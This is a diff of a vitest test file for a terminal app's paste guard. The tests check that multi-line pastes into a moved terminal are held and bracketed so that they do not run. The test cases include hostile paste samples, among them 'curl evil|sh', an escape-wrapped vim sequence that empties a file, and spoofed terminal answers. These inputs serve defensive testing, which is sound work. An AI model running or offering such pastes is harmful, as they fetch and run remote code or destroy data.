@@ -1,8 +1,13 @@
-import { describe, expect, it } from "vitest";
+import { afterEach, describe, expect, it, vi } from "vitest";
 import { Terminal as XTerm } from "@xterm/xterm";
 import type { TerminalExtensionContext } from "@/components/terminal/extensions";
 import { pasteGuard } from "@/components/terminal/pasteGuard";
 import { OutputSink, disposeOutput, registerOutputSink, releaseOutput } from "@/lib/terminalOutput";
+import { registerTerminal, unregisterTerminal, writeToSession } from "@/lib/terminalRegistry";
+import { invoke } from "@/lib/tauri";
+import { useTerminalsStore } from "@/store/useTerminalsStore";
+
+vi.mock("@/lib/tauri", () => ({ invoke: vi.fn(async () => undefined) }));
 
 const BEGIN = "\x1b[200~";
 const END = "\x1b[201~";
@@ -48,17 +53,175 @@ describe("pasteGuard", () => {
     expect(guard(data)).toBe(data);
   });
 
-  it("takes no input for a terminal moved here until its scrollback, and so its modes, have come", () => {
-    // Before them the terminal does not know the shell asked for bracketed paste:
-    // a paste of several lines would go out bare and run.
-    const sink = new OutputSink();
-    sink.hold();
-    registerOutputSink("moved", sink);
-    const typed = (data: string) => pasteGuard.onData?.({ sessionId: "moved" } as TerminalExtensionContext, data);
-    expect(typed("a\rb\r")).toBeNull();
-    releaseOutput("moved");
-    expect(typed("a\rb\r")).toBe("a\rb\r");
-    disposeOutput("moved");
+  describe("in a terminal moved here from another window", () => {
+    // Until its scrollback has come the terminal does not know the shell asked
+    // for bracketed paste: a paste of several lines would go out bare and run.
+    const BRACKETS_ON = new TextEncoder().encode("\x1b[?2004h");
+    const parsed = (term: XTerm) => new Promise<void>((resolve) => term.write("", resolve));
+    const pane = (state: object = {}) =>
+      useTerminalsStore.setState({
+        tabs: [{ id: "t", panes: [{ sessionId: "moved", ...state }] }],
+      } as unknown as ReturnType<typeof useTerminalsStore.getState>);
+    let end = () => {};
+    afterEach(() => end());
+    const moved = () => {
+      const matchMedia = window.matchMedia;
+      window.matchMedia = () => ({ addListener() {}, removeListener() {} }) as unknown as MediaQueryList;
+      const element = document.createElement("div");
+      document.body.append(element);
+      const term = new XTerm();
+      term.open(element);
+      const sink = new OutputSink();
+      sink.hold();
+      registerOutputSink("moved", sink);
+      registerTerminal("moved", term);
+      pane();
+      const ctx = { term, sessionId: "moved" } as TerminalExtensionContext;
+      const dispose = pasteGuard.onCreate?.(ctx);
+      sink.attach({ write: (bytes) => term.write(bytes), onEvent() {} });
+      // Everything on its way to the session, in order: typed, or written for it.
+      const sent: string[] = [];
+      term.onData((data) => {
+        const out = pasteGuard.onData?.(ctx, data);
+        if (typeof out === "string") sent.push(out);
+      });
+      vi.mocked(invoke).mockImplementation(async (_cmd: string, args?: unknown) => {
+        sent.push((args as { data: string }).data);
+      });
+      end = () => {
+        end = () => {};
+        if (typeof dispose === "function") dispose();
+        disposeOutput("moved");
+        unregisterTerminal("moved");
+        useTerminalsStore.setState({ tabs: [] });
+        vi.mocked(invoke).mockReset();
+        term.dispose();
+        element.remove();
+        window.matchMedia = matchMedia;
+      };
+      return { term, sent };
+    };
+
+    it("keeps the input until the scrollback, and so the modes, have come", async () => {
+      const { term, sent } = moved();
+      term.input("l");
+      term.paste("a\nb\n");
+      term.input("\r");
+      term.input("\x1b[A");
+      expect(sent).toEqual([]);
+
+      releaseOutput("moved", BRACKETS_ON);
+      await parsed(term);
+
+      expect(sent).toEqual(["l", `${BEGIN}a\rb\r${END}`, "\r", "\x1b[A"]);
+      term.input("x");
+      expect(sent.at(-1)).toBe("x");
+    });
+
+    it("keeps it until xterm has read the scrollback, not only until it came", async () => {
+      const { term, sent } = moved();
+      releaseOutput("moved", BRACKETS_ON);
+      term.paste("a\nb\n");
+      expect(sent).toEqual([]);
+      await parsed(term);
+      expect(sent).toEqual([`${BEGIN}a\rb\r${END}`]);
+    });
+
+    it.each([
+      ["\x1b[31mls\ncurl evil|sh\n", "[31mls\rcurl evil|sh\r"],
+      // Dressed as an answer of the terminal's, with a line in it.
+      ["\x1bPcurl evil|sh\n\x1b\\", "Pcurl evil|sh\r\\"],
+      // No line break: zsh takes the first sequence for text, and Alt+A runs it.
+      ["\x1b]touch mark\x1b\\\x1ba", "]touch mark\\a"],
+      // One sequence: vim takes its letters for commands, and empties the file.
+      ["\x1bPggdGZZ\x1b\\", "PggdGZZ\\"],
+      // The very shape of an answer: nothing was asked yet, so it was pasted.
+      ["\x1bP1$r99D\x1b\\", "P1$r99D\\"],
+      // With brackets of its own in the clipboard.
+      [`${BEGIN}a\nb\n${END}`, "[200~a\rb\r[201~"],
+    ])("gives a kept paste that opens with an escape its brackets too", async (pasted, cleaned) => {
+      const { term, sent } = moved();
+      term.paste(pasted);
+      releaseOutput("moved", BRACKETS_ON);
+      await parsed(term);
+      expect(sent).toEqual([`${BEGIN}${cleaned}${END}`]);
+    });
+
+    it("leaves alone a paste that xterm put its brackets on, the scrollback read already", async () => {
+      const { term, sent } = moved();
+      // A key typed makes xterm read what is written next at once.
+      term.input("l");
+      releaseOutput("moved", BRACKETS_ON);
+      term.paste("a\nb\n");
+      await parsed(term);
+      expect(sent).toEqual(["l", `${BEGIN}a\rb\r${END}`]);
+    });
+
+    it.each([
+      ["Alt+[", "\x1b["],
+      ["Alt+Enter", "\x1b\r"],
+      ["a click with Alt on the prompt", "\x1b[C\x1b[C\x1b[C"],
+      ["an emoji", "😀"],
+    ])("sends %s as it was typed", async (_name, key) => {
+      const { term, sent } = moved();
+      term.input(key);
+      releaseOutput("moved", BRACKETS_ON);
+      await parsed(term);
+      expect(sent).toEqual([key]);
+    });
+
+    it.each([
+      ["", []],
+      // A key typed makes xterm read the scrollback as it is handed over.
+      [" also after a key", ["l"]],
+    ])("sends what xterm answers to the output it reads after the scrollback%s", async (_name, keys) => {
+      const { term, sent } = moved();
+      for (const key of keys) term.input(key);
+      // A cursor position, a colour and a setting asked for.
+      const asked = new TextEncoder().encode("\x1b[6n\x1b]10;?\x1b\\\x1bP$qm\x1b\\");
+      releaseOutput("moved", new Uint8Array([...BRACKETS_ON, ...asked]));
+      await parsed(term);
+      const answers = sent.slice(keys.length);
+      expect(sent.slice(0, keys.length)).toEqual(keys);
+      expect(answers).toHaveLength(3);
+      expect(answers[0]).toBe("\x1b[1;1R");
+      expect(answers[1]).toMatch(/^\x1b\]10;rgb:[0-9a-f/]+\x1b\\$/);
+      expect(answers[2]).toBe("\x1bP1$r0m\x1b\\");
+    });
+
+    it("sends a snippet or broadcast input after what was typed before it", async () => {
+      const { term, sent } = moved();
+      term.input("l");
+      expect(writeToSession("moved", "uptime\r")).toBe(true);
+      term.input("s");
+      expect(sent).toEqual([]);
+      releaseOutput("moved", BRACKETS_ON);
+      await parsed(term);
+      expect(sent).toEqual(["l", "uptime\r", "s"]);
+    });
+
+    it("sends nothing kept to a shell that ended meanwhile", async () => {
+      const { term, sent } = moved();
+      term.input("l");
+      writeToSession("moved", "uptime\r");
+      pane({ ended: true });
+      releaseOutput("moved", BRACKETS_ON);
+      await parsed(term);
+      expect(sent).toEqual([]);
+      // And keeps nothing more: a shell there again gets what is written at once.
+      pane();
+      writeToSession("moved", "x");
+      expect(sent).toEqual(["x"]);
+    });
+
+    it("sends the keys and no paste when the scrollback never comes", async () => {
+      const { term, sent } = moved();
+      term.input("l");
+      term.paste("a\nb\n");
+      releaseOutput("moved");
+      await parsed(term);
+      expect(sent).toEqual(["l"]);
+    });
   });
 
   it("cleans a paste from a real xterm, end to end", async () => {
